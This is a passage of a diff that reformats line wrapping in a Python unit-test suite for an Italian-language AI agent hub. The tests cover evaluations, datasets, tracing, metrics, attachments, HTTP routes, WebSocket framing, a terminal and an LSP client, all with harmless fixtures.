-        due = self.store.add_agent(name="Due", kind="api", provider="deepseek",
-                                   model="deepseek-reasoner")
-        out = evaluate_module.start(self.store, self.hub, self.events.append,
-                                    ["compito a", "compito b"], [uno, due])
-        self.assertTrue(_wait_for(
-            lambda: (self.store.evaluation(out["evaluationId"]) or {}).get("state")
-            == "finita", 20))
+        uno = self.store.add_agent(
+            name="Uno", kind="api", provider="deepseek", model="deepseek-chat"
+        )
+        due = self.store.add_agent(
+            name="Due", kind="api", provider="deepseek", model="deepseek-reasoner"
+        )
+        out = evaluate_module.start(
+            self.store, self.hub, self.events.append, ["compito a", "compito b"], [uno, due]
+        )
+        self.assertTrue(
+            _wait_for(
+                lambda: (self.store.evaluation(out["evaluationId"]) or {}).get("state") == "finita",
+                20,
+            )
+        )
         row = self.store.evaluation(out["evaluationId"])
         self.assertEqual(len(row["results"]), 4)
         table = evaluate_module.summarise(row["results"])
@@ -5531,15 +6228,19 @@ class TestEvaluate(HubCase):
 
     def test_a_silent_model_is_counted_as_failed_not_as_free(self):
         self.install(FakeProvider(fail="servizio giu'"))
-        agent = self.store.add_agent(name="Muto", kind="api", provider="deepseek",
-                                     model="deepseek-chat")
-        out = evaluate_module.start(self.store, self.hub, self.events.append,
-                                    ["compito a"], [agent])
-        self.assertTrue(_wait_for(
-            lambda: (self.store.evaluation(out["evaluationId"]) or {}).get("state")
-            == "finita", 20))
-        table = evaluate_module.summarise(
-            self.store.evaluation(out["evaluationId"])["results"])
+        agent = self.store.add_agent(
+            name="Muto", kind="api", provider="deepseek", model="deepseek-chat"
+        )
+        out = evaluate_module.start(
+            self.store, self.hub, self.events.append, ["compito a"], [agent]
+        )
+        self.assertTrue(
+            _wait_for(
+                lambda: (self.store.evaluation(out["evaluationId"]) or {}).get("state") == "finita",
+                20,
+            )
+        )
+        table = evaluate_module.summarise(self.store.evaluation(out["evaluationId"])["results"])
         self.assertEqual(table[0]["failed"], 1)
         self.assertEqual(table[0]["answered"], 0)
 
@@ -5557,17 +6258,25 @@ class TestEvalQuality(HubCase):
             if agent["name"] == "Giudice":
                 return "8 - buona, ma manca un dettaglio"
             return "una risposta utile"
+
         self.install(FakeProvider(reply=reply))
-        worker = self.store.add_agent(name="Operaio", kind="api",
-                                      provider="deepseek", model="m")
-        judge = self.store.add_agent(name="Giudice", kind="api",
-                                     provider="deepseek", model="j")
-        out = evaluate_module.start(self.store, self.hub, self.events.append,
-                                    ["compito a"], [worker], judge=judge,
-                                    criteria="sii utile")
-        self.assertTrue(_wait_for(
-            lambda: (self.store.evaluation(out["evaluationId"]) or {}).get("state")
-            == "finita", 20))
+        worker = self.store.add_agent(name="Operaio", kind="api", provider="deepseek", model="m")
+        judge = self.store.add_agent(name="Giudice", kind="api", provider="deepseek", model="j")
+        out = evaluate_module.start(
+            self.store,
+            self.hub,
+            self.events.append,
+            ["compito a"],
+            [worker],
+            judge=judge,
+            criteria="sii utile",
+        )
+        self.assertTrue(
+            _wait_for(
+                lambda: (self.store.evaluation(out["evaluationId"]) or {}).get("state") == "finita",
+                20,
+            )
+        )
         results = self.store.evaluation(out["evaluationId"])["results"]
         self.assertEqual(len(results), 1)
         self.assertEqual(results[0]["score"], 8.0)
@@ -5575,10 +6284,8 @@ class TestEvalQuality(HubCase):
 
     def test_summarise_includes_the_average_score(self):
         rows = [
-            {"agent": "A", "model": "m", "answered": True, "ms": 100,
-             "costUsd": 0.01, "score": 8},
-            {"agent": "A", "model": "m", "answered": True, "ms": 200,
-             "costUsd": 0.02, "score": 6},
+            {"agent": "A", "model": "m", "answered": True, "ms": 100, "costUsd": 0.01, "score": 8},
+            {"agent": "A", "model": "m", "answered": True, "ms": 200, "costUsd": 0.02, "score": 6},
         ]
         table = evaluate_module.summarise(rows)
         self.assertEqual(table[0]["scoreAvg"], 7.0)
@@ -5586,15 +6293,17 @@ class TestEvalQuality(HubCase):
 
     def test_a_human_can_annotate_a_result(self):
         self.install(FakeProvider())
-        agent = self.store.add_agent(name="Uno", kind="api",
-                                     provider="deepseek", model="m")
-        out = evaluate_module.start(self.store, self.hub, self.events.append,
-                                    ["compito a"], [agent])
-        self.assertTrue(_wait_for(
-            lambda: (self.store.evaluation(out["evaluationId"]) or {}).get("state")
-            == "finita", 20))
-        updated = self.store.annotate_evaluation(out["evaluationId"], 0, 6,
-                                                 "cosi' cosi'")
+        agent = self.store.add_agent(name="Uno", kind="api", provider="deepseek", model="m")
+        out = evaluate_module.start(
+            self.store, self.hub, self.events.append, ["compito a"], [agent]
+        )
+        self.assertTrue(
+            _wait_for(
+                lambda: (self.store.evaluation(out["evaluationId"]) or {}).get("state") == "finita",
+                20,
+            )
+        )
+        updated = self.store.annotate_evaluation(out["evaluationId"], 0, 6, "cosi' cosi'")
         self.assertEqual(updated["results"][0]["humanScore"], 6)
         self.assertEqual(updated["results"][0]["humanComment"], "cosi' cosi'")
 
@@ -5603,8 +6312,9 @@ class TestEvalDatasets(HubCase):
     """Una raccolta di compiti con la sua rubrica, per rifare la prova."""
 
     def test_a_dataset_holds_tasks_and_criteria(self):
-        ds = self.store.add_eval_dataset("Supporto", ["compito a", "compito b"],
-                                         criteria="sii cortese")
+        ds = self.store.add_eval_dataset(
+            "Supporto", ["compito a", "compito b"], criteria="sii cortese"
+        )
         self.assertEqual(ds["tasks"], ["compito a", "compito b"])
         self.assertEqual(ds["criteria"], "sii cortese")
 
@@ -5615,14 +6325,12 @@ class TestEvalDatasets(HubCase):
     def test_datasets_are_isolated_per_owner(self):
         self.store.add_eval_dataset("Mio", ["a"], owner="alice")
         self.store.add_eval_dataset("Suo", ["b"], owner="bob")
-        self.assertEqual([d["name"] for d in self.store.eval_datasets("alice")],
-                         ["Mio"])
+        self.assertEqual([d["name"] for d in self.store.eval_datasets("alice")], ["Mio"])
         self.assertEqual(len(self.store.eval_datasets()), 2)
 
     def test_a_dataset_can_be_updated_and_deleted(self):
         ds = self.store.add_eval_dataset("N", ["a"])
-        changed = self.store.update_eval_dataset(ds["id"], name="M",
-                                                 tasks=["a", "b"])
+        changed = self.store.update_eval_dataset(ds["id"], name="M", tasks=["a", "b"])
         self.assertEqual(changed["name"], "M")
         self.assertEqual(changed["tasks"], ["a", "b"])
         self.assertTrue(self.store.delete_eval_dataset(ds["id"]))
@@ -5633,10 +6341,17 @@ class TestTracing(HubCase):
     """Una traccia ad albero: il lavoro di un turno, passo per passo."""
 
     def test_a_span_holds_its_fields(self):
-        span = self.store.add_span(trace_id="t1", kind="modello", name="Dora",
-                                   agent={"id": "a1", "name": "Dora", "model": "m"},
-                                   tokens_in=100, tokens_out=50, ms=120,
-                                   cost_usd=0.01, output="ciao")
+        span = self.store.add_span(
+            trace_id="t1",
+            kind="modello",
+            name="Dora",
+            agent={"id": "a1", "name": "Dora", "model": "m"},
+            tokens_in=100,
+            tokens_out=50,
+            ms=120,
+            cost_usd=0.01,
+            output="ciao",
+        )
         self.assertEqual(span["kind"], "modello")
         self.assertEqual(span["tokensIn"], 100)
         self.assertEqual(span["tokensOut"], 50)
@@ -5652,10 +6367,12 @@ class TestTracing(HubCase):
 
     def test_traces_summarises_span_count_and_cost(self):
         self.store.add_span(trace_id="t1", span_id="t1", kind="traccia", name="Dora")
-        self.store.add_span(trace_id="t1", parent_id="t1", kind="modello",
-                            name="Dora", cost_usd=0.02)
-        self.store.add_span(trace_id="t1", parent_id="t1", kind="modello",
-                            name="Dora", cost_usd=0.03)
+        self.store.add_span(
+            trace_id="t1", parent_id="t1", kind="modello", name="Dora", cost_usd=0.02
+        )
+        self.store.add_span(
+            trace_id="t1", parent_id="t1", kind="modello", name="Dora", cost_usd=0.03
+        )
         traces = self.store.traces()
         self.assertEqual(len(traces), 1)
         self.assertEqual(traces[0]["spans"], 3)
@@ -5663,13 +6380,17 @@ class TestTracing(HubCase):
 
     def test_a_real_turn_leaves_a_trace(self):
         fake = self.install(FakeProvider())
-        agent = self.store.add_agent(name="Dora", kind="api",
-                                     provider="deepseek", model="m")
+        agent = self.store.add_agent(name="Dora", kind="api", provider="deepseek", model="m")
         out = self.hub.say_to_agent(agent["id"], "ciao")
         self.assertTrue(_wait_for(lambda: len(fake.calls) == 1, 5))
-        self.assertTrue(_wait_for(
-            lambda: any(s["kind"] == "modello"
-                        for s in self.store.spans_for_trace(out["jobId"])), 5))
+        self.assertTrue(
+            _wait_for(
+                lambda: any(
+                    s["kind"] == "modello" for s in self.store.spans_for_trace(out["jobId"])
+                ),
+                5,
+            )
+        )
         kinds = [s["kind"] for s in self.store.spans_for_trace(out["jobId"])]
         self.assertIn("traccia", kinds)
         self.assertIn("modello", kinds)
@@ -5679,8 +6400,9 @@ class TestMetrics(HubCase):
     """La salute del lavoro in un colpo: costo, latenza, qualita' ed errori."""
 
     def _reply(self, agent_id: str, name: str, cost: float, ms: int) -> None:
-        self.store.add_message("agent:" + agent_id, "agent", name, "risposta",
-                               agent_id=agent_id, cost_usd=cost, ms=ms)
+        self.store.add_message(
+            "agent:" + agent_id, "agent", name, "risposta", agent_id=agent_id, cost_usd=cost, ms=ms
+        )
 
     def test_metrics_summarises_cost_and_latency(self):
         agent = self.store.add_agent(name="Dora", provider="deepseek", model="m")
@@ -5697,8 +6419,9 @@ class TestMetrics(HubCase):
     def test_metrics_reports_errors_from_spans(self):
         self.store.add_span(trace_id="t", span_id="t", kind="traccia", name="Dora")
         self.store.add_span(trace_id="t", parent_id="t", kind="modello", name="Dora")
-        self.store.add_span(trace_id="t", parent_id="t", kind="modello", name="Dora",
-                            error="servizio giu'")
+        self.store.add_span(
+            trace_id="t", parent_id="t", kind="modello", name="Dora", error="servizio giu'"
+        )
         m = self.store.metrics()
         self.assertEqual(m["errors"]["total"], 2)
         self.assertEqual(m["errors"]["errored"], 1)
@@ -5706,10 +6429,14 @@ class TestMetrics(HubCase):
 
     def test_metrics_collects_quality_from_evaluations(self):
         ev = self.store.add_evaluation(1, ["Dora"])
-        self.store.update_evaluation(ev["id"], [
-            {"agent": "Dora", "answered": True, "score": 8, "ms": 10, "costUsd": 0},
-            {"agent": "Dora", "answered": True, "score": 6, "ms": 20, "costUsd": 0}],
-            "finita")
+        self.store.update_evaluation(
+            ev["id"],
+            [
+                {"agent": "Dora", "answered": True, "score": 8, "ms": 10, "costUsd": 0},
+                {"agent": "Dora", "answered": True, "score": 6, "ms": 20, "costUsd": 0},
+            ],
+            "finita",
+        )
         m = self.store.metrics()
         self.assertEqual(m["quality"][0]["agent"], "Dora")
         self.assertEqual(m["quality"][0]["scoreAvg"], 7.0)
@@ -5829,8 +6556,7 @@ class TestApiKeys(unittest.TestCase):
         self.store = _temp_store()
 
     def test_a_key_resolves_by_token_hash_and_holds_scopes(self):
-        key = self.store.add_api_key("u1", "bot", auth.hash_token("secret-token"),
-                                     ["read"])
+        key = self.store.add_api_key("u1", "bot", auth.hash_token("secret-token"), ["read"])
         self.assertEqual(key["scopes"], ["read"])
         row = self.store.api_key_by_token_hash(auth.hash_token("secret-token"))
         self.assertEqual(row["user_id"], "u1")
@@ -5873,8 +6599,9 @@ class TestLabels(unittest.TestCase):
     def test_labels_list_every_resource(self):
         self.store.set_label("agent:1", pinned=True)
         self.store.set_label("room:2", tags=["x"])
-        self.assertEqual({label["resource"] for label in self.store.labels()},
-                         {"agent:1", "room:2"})
+        self.assertEqual(
+            {label["resource"] for label in self.store.labels()}, {"agent:1", "room:2"}
+        )
 
     def test_deleting_a_resource_removes_its_label(self):
         agent = self.store.add_agent(name="Pin")
@@ -5927,8 +6654,7 @@ class TestTemplates(unittest.TestCase):
     """Le variabili dinamiche nei prompt."""
 
     def test_known_variables_are_replaced(self):
-        out = templates.render("sono {{AGENT_NAME}}, oggi {{CURRENT_DATE}}",
-                               {"AGENT_NAME": "Dora"})
+        out = templates.render("sono {{AGENT_NAME}}, oggi {{CURRENT_DATE}}", {"AGENT_NAME": "Dora"})
         self.assertIn("Dora", out)
         self.assertNotIn("{{AGENT_NAME}}", out)
         self.assertNotIn("{{CURRENT_DATE}}", out)
@@ -5937,12 +6663,15 @@ class TestTemplates(unittest.TestCase):
         self.assertEqual(templates.render("{{NON_ESISTE}}"), "{{NON_ESISTE}}")
 
     def test_context_overrides_defaults(self):
-        self.assertEqual(templates.render("io {{USER_NAME}}", {"USER_NAME": "Alice"}),
-                         "io Alice")
+        self.assertEqual(templates.render("io {{USER_NAME}}", {"USER_NAME": "Alice"}), "io Alice")
 
     def test_variables_reach_the_identity(self):
-        agent = {"name": "Dora", "role": "", "instructions": "io sono {{AGENT_NAME}}",
-                 "capabilities": []}
+        agent = {
+            "name": "Dora",
+            "role": "",
+            "instructions": "io sono {{AGENT_NAME}}",
+            "capabilities": [],
+        }
         self.assertIn("io sono Dora", compose_identity(agent))
 
 
@@ -5953,30 +6682,37 @@ class TestStructured(unittest.TestCase):
         self.assertEqual(structured.parse_json('{"a": 1}'), {"a": 1})
 
     def test_parses_fenced_json(self):
-        self.assertEqual(structured.parse_json('prima\n```json\n{"b": 2}\n```\ndopo'),
-                         {"b": 2})
+        self.assertEqual(structured.parse_json('prima\n```json\n{"b": 2}\n```\ndopo'), {"b": 2})
 
     def test_returns_none_for_garbage(self):
         self.assertIsNone(structured.parse_json("nessun json qui"))
 
     def test_schema_instruction_mentions_the_schema(self):
         out = structured.json_schema_instruction(
-            {"type": "object", "properties": {"x": {"type": "string"}}})
+            {"type": "object", "properties": {"x": {"type": "string"}}}
+        )
         self.assertIn("JSON", out)
         self.assertIn("x", out)
 
     def test_parses_the_first_object_among_many(self):
-        self.assertEqual(structured.parse_json('opzioni: {"a": 1} oppure {"b": 2}'),
-                         {"a": 1})
+        self.assertEqual(structured.parse_json('opzioni: {"a": 1} oppure {"b": 2}'), {"a": 1})
 
 
 class TestOpenApi(unittest.TestCase):
     """La scoperta degli strumenti da una specifica OpenAPI."""
 
     def test_parse_lists_operations(self):
-        spec = {"paths": {"/users": {"get": {
-            "operationId": "listUsers", "summary": "elenco",
-            "parameters": [{"name": "q", "in": "query", "required": True}]}}}}
+        spec = {
+            "paths": {
+                "/users": {
+                    "get": {
+                        "operationId": "listUsers",
+                        "summary": "elenco",
+                        "parameters": [{"name": "q", "in": "query", "required": True}],
+                    }
+                }
+            }
+        }
         tools = openapi.parse(spec)
         self.assertEqual(len(tools), 1)
         self.assertEqual(tools[0]["name"], "listUsers")
@@ -5990,13 +6726,20 @@ class TestOpenApi(unittest.TestCase):
 
 # ------------------------------------------------------------- allegati
 
+
 class TestAttachmentBlocks(unittest.TestCase):
     """Un'immagine viaggia come immagine, e chi non la sa leggere lo dice."""
 
     def _messages(self):
-        return [{"role": "user", "content": [
-            {"text": "guarda qui", "cache": True},
-            {"image": {"mime": "image/png", "data": "QUJD", "name": "foto.png"}}]}]
+        return [
+            {
+                "role": "user",
+                "content": [
+                    {"text": "guarda qui", "cache": True},
+                    {"image": {"mime": "image/png", "data": "QUJD", "name": "foto.png"}},
+                ],
+            }
+        ]
 
     def test_the_text_form_names_the_attachment_instead_of_dropping_it(self):
         text = providers.text_of(self._messages()[0]["content"])
@@ -6004,23 +6747,22 @@ class TestAttachmentBlocks(unittest.TestCase):
         self.assertIn("foto.png", text)
 
     def test_anthropic_gets_a_real_image_block(self):
-        shaped = providers._anthropic_messages(self._messages(), True)   # noqa: SLF001
+        shaped = providers._anthropic_messages(self._messages(), True)  # noqa: SLF001
         kinds = [b["type"] for b in shaped[0]["content"]]
         self.assertEqual(kinds, ["text", "image"])
         self.assertEqual(shaped[0]["content"][1]["source"]["media_type"], "image/png")
-        self.assertEqual(shaped[0]["content"][0].get("cache_control"),
-                         {"type": "ephemeral"})
+        self.assertEqual(shaped[0]["content"][0].get("cache_control"), {"type": "ephemeral"})
 
     def test_an_openai_message_without_images_stays_a_plain_string(self):
-        plain = providers._openai_content(                                # noqa: SLF001
-            {"role": "user", "content": [{"text": "solo testo"}]})
+        plain = providers._openai_content(  # noqa: SLF001
+            {"role": "user", "content": [{"text": "solo testo"}]}
+        )
         self.assertEqual(plain, "solo testo")
 
     def test_an_openai_message_with_an_image_becomes_parts(self):
-        parts = providers._openai_content(self._messages()[0])            # noqa: SLF001
+        parts = providers._openai_content(self._messages()[0])  # noqa: SLF001
         self.assertEqual([p["type"] for p in parts], ["text", "image_url"])
-        self.assertTrue(parts[1]["image_url"]["url"].startswith(
-            "data:image/png;base64,"))
+        self.assertTrue(parts[1]["image_url"]["url"].startswith("data:image/png;base64,"))
 
 
 class TestAttachmentsInWork(HubCase):
@@ -6034,9 +6776,11 @@ class TestAttachmentsInWork(HubCase):
         picture.write_bytes(b"\x89PNG\r\n\x1a\n finto ma sufficiente")
 
         def attach(message_id):
-            return [self.store.add_attachment(message_id, "schermata.png",
-                                              "image/png", picture.stat().st_size,
-                                              str(picture))]
+            return [
+                self.store.add_attachment(
+                    message_id, "schermata.png", "image/png", picture.stat().st_size, str(picture)
+                )
+            ]
 
         self.hub.say_to_agent(agent["id"], "che si vede?", attach)
         self.assertTrue(_wait_for(lambda: len(fake.calls) == 1))
@@ -6051,9 +6795,11 @@ class TestAttachmentsInWork(HubCase):
         agent = self.store.add_agent(name="Lettore")
 
         def attach(message_id):
-            return [self.store.add_attachment(message_id, "note.txt",
-                                              "text/plain", 20, "",
-                                              "il capitolato cambia il lunedi")]
+            return [
+                self.store.add_attachment(
+                    message_id, "note.txt", "text/plain", 20, "", "il capitolato cambia il lunedi"
+                )
+            ]
 
         self.hub.say_to_agent(agent["id"], "leggi questo", attach)
         self.assertTrue(_wait_for(lambda: len(fake.calls) == 1))
@@ -6066,9 +6812,11 @@ class TestAttachmentsInWork(HubCase):
         agent = self.store.add_agent(name="Occhio")
 
         def attach(message_id):
-            return [self.store.add_attachment(message_id, "sparita.png",
-                                              "image/png", 10,
-                                              "/non/ci/sono/sparita.png")]
+            return [
+                self.store.add_attachment(
+                    message_id, "sparita.png", "image/png", 10, "/non/ci/sono/sparita.png"
+                )
+            ]
 
         self.hub.say_to_agent(agent["id"], "e questa?", attach)
         self.assertTrue(_wait_for(lambda: len(fake.calls) == 1))
@@ -6087,9 +6835,11 @@ class TestEvalHttp(ServerCase):
     """Le rotte dei dataset e dell'annotazione, viste da un browser vero."""
 
     def test_the_dataset_routes_create_list_and_delete(self):
-        _, created = self.call("POST", "/api/eval-datasets",
-                               {"name": "Prova", "tasks": ["a", "b"],
-                                "criteria": "chiaro"})
+        _, created = self.call(
+            "POST",
+            "/api/eval-datasets",
+            {"name": "Prova", "tasks": ["a", "b"], "criteria": "chiaro"},
+        )
         ds = created["dataset"]
         self.assertEqual(ds["tasks"], ["a", "b"])
         _, listed = self.call("GET", "/api/eval-datasets")
@@ -6098,16 +6848,15 @@ class TestEvalHttp(ServerCase):
         self.assertEqual(gone["deleted"], ds["id"])
 
     def test_an_empty_dataset_is_refused(self):
-        status, _ = self.call("POST", "/api/eval-datasets",
-                              {"name": "", "tasks": ["a"]})
+        status, _ = self.call("POST", "/api/eval-datasets", {"name": "", "tasks": ["a"]})
         self.assertEqual(status, 400)
-        status, _ = self.call("POST", "/api/eval-datasets",
-                              {"name": "X", "tasks": []})
+        status, _ = self.call("POST", "/api/eval-datasets", {"name": "X", "tasks": []})
         self.assertEqual(status, 400)
 
     def test_starting_with_an_unknown_dataset_is_refused(self):
-        status, _ = self.call("POST", "/api/evaluations",
-                              {"agentIds": [], "datasetId": "0123456789ab"})
+        status, _ = self.call(
+            "POST", "/api/evaluations", {"agentIds": [], "datasetId": "0123456789ab"}
+        )
         self.assertEqual(status, 400)
 
 
@@ -6115,13 +6864,16 @@ class TestTracingHttp(ServerCase):
     """Le rotte delle tracce, viste da un browser vero."""
 
     def test_the_trace_routes_list_and_open(self):
-        self.server_module.STORE.add_span(trace_id="a1b2c3d4e5f6",
-                                          span_id="a1b2c3d4e5f6",
-                                          kind="traccia", name="Dora")
-        self.server_module.STORE.add_span(trace_id="a1b2c3d4e5f6",
-                                          parent_id="a1b2c3d4e5f6",
-                                          kind="modello", name="Dora",
-                                          cost_usd=0.01)
+        self.server_module.STORE.add_span(
+            trace_id="a1b2c3d4e5f6", span_id="a1b2c3d4e5f6", kind="traccia", name="Dora"
+        )
+        self.server_module.STORE.add_span(
+            trace_id="a1b2c3d4e5f6",
+            parent_id="a1b2c3d4e5f6",
+            kind="modello",
+            name="Dora",
+            cost_usd=0.01,
+        )
         _, listed = self.call("GET", "/api/traces")
         self.assertTrue(any(t["id"] == "a1b2c3d4e5f6" for t in listed["traces"]))
         _, opened = self.call("GET", "/api/traces/a1b2c3d4e5f6")
@@ -6144,12 +6896,10 @@ class TestKnowledgeRagHttp(ServerCase):
     """La rotta del contesto: i pezzi pertinenti, o tutta la base."""
 
     def test_the_context_route_returns_the_block_or_everything(self):
-        self.server_module.STORE.knowledge.ingest(
-            "Guida", "il server ascolta sulla porta 8801")
+        self.server_module.STORE.knowledge.ingest("Guida", "il server ascolta sulla porta 8801")
         _, full = self.call("POST", "/api/knowledge/context", {"full": True})
         self.assertIn("tutti i documenti", full["context"])
-        _, block = self.call("POST", "/api/knowledge/context",
-                             {"query": "porta del server"})
+        _, block = self.call("POST", "/api/knowledge/context", {"query": "porta del server"})
         self.assertIn("CONOSCENZA", block["context"])
 
 
@@ -6157,16 +6907,15 @@ class TestPromptVersioningHttp(ServerCase):
     """Le rotte di versioni, deploy, metriche e playground."""
 
     def test_versions_deploy_and_metrics_roundtrip(self):
-        _, created = self.call("POST", "/api/prompts",
-                               {"title": "r", "text": "uno"})
+        _, created = self.call("POST", "/api/prompts", {"title": "r", "text": "uno"})
         pid = created["prompt"]["id"]
-        _, saved = self.call("POST", f"/api/prompts/{pid}/versions",
-                             {"text": "due", "note": "migliorato"})
+        _, saved = self.call(
+            "POST", f"/api/prompts/{pid}/versions", {"text": "due", "note": "migliorato"}
+        )
         self.assertEqual(saved["version"]["version"], 2)
         _, versions = self.call("GET", f"/api/prompts/{pid}/versions")
         self.assertEqual(len(versions["versions"]), 2)
-        _, deployed = self.call("POST", f"/api/prompts/{pid}/deploy",
-                                {"version": 1})
+        _, deployed = self.call("POST", f"/api/prompts/{pid}/deploy", {"version": 1})
         self.assertEqual(deployed["deployed"]["version"], 1)
         _, metrics = self.call("GET", f"/api/prompts/{pid}/metrics")
         self.assertEqual(metrics["metrics"], [])
@@ -6174,12 +6923,14 @@ class TestPromptVersioningHttp(ServerCase):
 
     def test_the_playground_runs_a_prompt_and_records_a_run(self):
         agent = self.server_module.STORE.add_agent(
-            name="eco", kind="terminal",
-            params={"command": _script(ECHO_SCRIPT)})
+            name="eco", kind="terminal", params={"command": _script(ECHO_SCRIPT)}
+        )
         prompt = self.server_module.STORE.add_prompt("p", "testo")
-        _, out = self.call("POST", "/api/playground",
-                           {"agentId": agent["id"], "prompt": "ciao",
-                            "promptId": prompt["id"], "version": 1})
+        _, out = self.call(
+            "POST",
+            "/api/playground",
+            {"agentId": agent["id"], "prompt": "ciao", "promptId": prompt["id"], "version": 1},
+        )
         self.assertIn("text", out)
         self.assertEqual(out["run"]["version"], 1)
         _, metrics = self.call("GET", f"/api/prompts/{prompt['id']}/metrics")
@@ -6201,11 +6952,11 @@ class TestProductivityHttp(ServerCase):
         self.server_module.STORE.delete_api_key(made["key"]["id"])
 
     def test_labels_and_export_routes(self):
-        _, label = self.call("POST", "/api/labels",
-                             {"resource": "agent:pin", "pinned": True, "tags": ["x"]})
+        _, label = self.call(
+            "POST", "/api/labels", {"resource": "agent:pin", "pinned": True, "tags": ["x"]}
+        )
         self.assertTrue(label["label"]["pinned"])
-        self.server_module.STORE.add_message("agent:pin", "user", "Operatore",
-                                             "ciao mondo")
+        self.server_module.STORE.add_message("agent:pin", "user", "Operatore", "ciao mondo")
         _, out = self.call("POST", "/api/export", {"format": "csv"})
         self.assertIn("createdAt", out["content"].splitlines()[0])
         self.assertEqual(out["format"], "csv")
@@ -6215,20 +6966,32 @@ class TestExtensibilityHttp(ServerCase):
     """Webhook per i flussi e scoperta OpenAPI."""
 
     def test_openapi_discovery_route(self):
-        _, out = self.call("POST", "/api/openapi/discover",
-                           {"spec": {"paths": {"/ping": {"get": {"operationId": "ping"}}}}})
+        _, out = self.call(
+            "POST",
+            "/api/openapi/discover",
+            {"spec": {"paths": {"/ping": {"get": {"operationId": "ping"}}}}},
+        )
         self.assertEqual(out["tools"][0]["name"], "ping")
 
     def test_webhook_trigger_runs_a_workflow_with_input(self):
         agent = self.server_module.STORE.add_agent(
-            name="eco", kind="terminal",
-            params={"command": _script(ECHO_SCRIPT)})
+            name="eco", kind="terminal", params={"command": _script(ECHO_SCRIPT)}
+        )
         wf = self.server_module.STORE.add_workflow(
-            "flusso", {"nodes": [{"id": "n1", "type": "agent",
-                                  "agentId": agent["id"], "text": "ripeti {{INPUT}}"}],
-                       "edges": []})
-        _, out = self.call("POST", f"/api/workflows/{wf['id']}/trigger",
-                           {"text": "ciao"})
+            "flusso",
+            {
+                "nodes": [
+                    {
+                        "id": "n1",
+                        "type": "agent",
+                        "agentId": agent["id"],
+                        "text": "ripeti {{INPUT}}",
+                    }
+                ],
+                "edges": [],
+            },
+        )
+        _, out = self.call("POST", f"/api/workflows/{wf['id']}/trigger", {"text": "ciao"})
         self.assertIn("runId", out)
         self.server_module.STORE.delete_workflow(wf["id"])
         self.server_module.STORE.delete_agent(agent["id"])
@@ -6236,16 +6999,15 @@ class TestExtensibilityHttp(ServerCase):
 
 # ------------------------------------------------------------------ terminale
 
+
 class TestWebSocketFraming(unittest.TestCase):
     """Il protocollo WebSocket, ridotto a funzioni pure."""
 
     def test_the_accept_key_matches_the_rfc_vector(self):
-        self.assertEqual(ws.accept_key("dGhlIHNhbXBsZSBub25jZQ=="),
-                         "s3pPLMBiTxaQ9kYGzzhZRbK+xOo=")
+        self.assertEqual(ws.accept_key("dGhlIHNhbXBsZSBub25jZQ=="), "s3pPLMBiTxaQ9kYGzzhZRbK+xOo=")
 
     def test_a_frame_roundtrips_through_the_decoder(self):
-        for opcode, payload in ((ws.OP_TEXT, b"ciao"),
-                                (ws.OP_BINARY, b"\x00\x01\xff")):
+        for opcode, payload in ((ws.OP_TEXT, b"ciao"), (ws.OP_BINARY, b"\x00\x01\xff")):
             decoder = ws.FrameDecoder()
             decoder.feed(ws.encode_frame(opcode, payload))
             self.assertEqual(decoder.next(), (opcode, payload))
@@ -6269,9 +7031,9 @@ class TestWebSocketFraming(unittest.TestCase):
 
     def test_a_fragmented_message_is_reassembled(self):
         decoder = ws.FrameDecoder()
-        decoder.feed(bytes([0x01, 0x03]) + b"hel")   # testo, fin=0
+        decoder.feed(bytes([0x01, 0x03]) + b"hel")  # testo, fin=0
         self.assertIsNone(decoder.next())
-        decoder.feed(bytes([0x80, 0x02]) + b"lo")    # continuazione, fin=1
+        decoder.feed(bytes([0x80, 0x02]) + b"lo")  # continuazione, fin=1
         self.assertEqual(decoder.next(), (ws.OP_TEXT, b"hello"))
 
     def test_a_ping_is_reported_and_a_pong_is_ignored(self):
@@ -6320,8 +7082,7 @@ class TestTerminal(unittest.TestCase):
     """Il terminale dietro un finto backend e dietro un processo vero."""
 
     def test_it_runs_a_real_process_and_keeps_its_output(self):
-        term = terminal.Terminal(command=[sys.executable, "-u", "-c",
-                                          "print('ciao')"])
+        term = terminal.Terminal(command=[sys.executable, "-u", "-c", "print('ciao')"])
         collected = bytearray()
 
         def drained():
@@ -6349,6 +7110,7 @@ class TestTerminal(unittest.TestCase):
 
 # ------------------------------------------------------------ linguaggio
 
+
 class TestLsp(unittest.TestCase):
     """Il client LSP: framing del protocollo e, se installato, risposte vere."""
 
@@ -6365,8 +7127,9 @@ class TestLsp(unittest.TestCase):
         with tempfile.TemporaryDirectory() as tmp:
             root = Path(tmp)
             (root / "mod.py").write_text(
-                "def saluto():\n    \"\"\"Un saluto.\"\"\"\n    return 'ciao'\n\nsaluto()\n",
-                encoding="utf-8")
+                'def saluto():\n    """Un saluto."""\n    return \'ciao\'\n\nsaluto()\n',
+                encoding="utf-8",
+            )
             (root / "rotto.py").write_text("def f(:\n    pass\n", encoding="utf-8")
             client = lsp.LspClient()
             try:
@@ -6378,8 +7141,9 @@ class TestLsp(unittest.TestCase):
                 definition = client.definition(root, "mod.py", 4, 0)
                 self.assertIsNotNone(definition)
                 self.assertEqual(definition["path"], "mod.py")
-                diags = client.open(root, "rotto.py",
-                                    (root / "rotto.py").read_text(encoding="utf-8"))
+                diags = client.open(
+                    root, "rotto.py", (root / "rotto.py").read_text(encoding="utf-8")
+                )
                 self.assertTrue(any(d["severity"] == 1 for d in diags))
             finally:
                 client.close()
@@ -6387,41 +7151,48 @@ class TestLsp(unittest.TestCase):
 
 # -------------------------------------------------- hunk (diff per-hunk)
 
+
 class TestSelfeditHunks(unittest.TestCase):
     """Un diff unificato ridotto a hunk, applicati uno alla volta."""
 
     def test_a_diff_is_split_into_hunks(self):
-        diff = ("--- a.py\n+++ a.py (proposto)\n"
-                "@@ -1,3 +1,3 @@\n def f():\n-    return 1\n+    return 2\n"
-                "@@ -10,2 +10,2 @@\n-    y = 9\n+    y = 10\n")
+        diff = (
+            "--- a.py\n+++ a.py (proposto)\n"
+            "@@ -1,3 +1,3 @@\n def f():\n-    return 1\n+    return 2\n"
+            "@@ -10,2 +10,2 @@\n-    y = 9\n+    y = 10\n"
+        )
         hunks = selfedit.parse_hunks(diff)
         self.assertEqual(len(hunks), 2)
         self.assertEqual(hunks[0]["oldStart"], 1)
         self.assertEqual(hunks[1]["oldStart"], 10)
-        self.assertEqual([entry["kind"] for entry in hunks[0]["lines"]],
-                         ["context", "del", "add"])
+        self.assertEqual([entry["kind"] for entry in hunks[0]["lines"]], ["context", "del", "add"])
 
     def test_selected_hunks_are_applied_only_those(self):
